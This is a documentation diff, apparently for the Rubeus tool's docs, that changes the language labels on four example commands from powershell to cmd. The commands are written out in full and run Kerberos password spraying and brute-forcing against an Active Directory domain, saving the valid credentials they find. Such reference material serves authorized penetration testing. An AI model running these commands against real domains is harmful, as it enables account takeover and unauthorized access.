@@ -68,19 +68,19 @@ The `brute` command performs Kerberos-based password bruteforcing and password s
 
 <CodeGroup>
 
-```powershell Single password spray against a user list
+```cmd Single password spray against a user list
 Rubeus.exe brute /password:Winter2024! /users:C:\temp\users.txt /domain:corp.local /dc:dc01.corp.local /outfile:valid_creds.txt
 ```
 
-```powershell Password list against a single target user
+```cmd Password list against a single target user
 Rubeus.exe brute /passwords:C:\temp\passwords.txt /user:jdoe /domain:corp.local /nowrap
 ```
 
-```powershell Spray against users in a specific OU
+```cmd Spray against users in a specific OU
 Rubeus.exe brute /password:Spring2024! /ou:OU=ServiceAccounts,DC=corp,DC=local /domain:corp.local /noticket /verbose
 ```
 
-```powershell Spray using alternate credentials for LDAP user enumeration
+```cmd Spray using alternate credentials for LDAP user enumeration
 Rubeus.exe brute /password:Welcome1 /domain:corp.local /creduser:corp.local\ldapquery /credpassword:LdapPass1 /outfile:valid_creds.txt
 ```
 
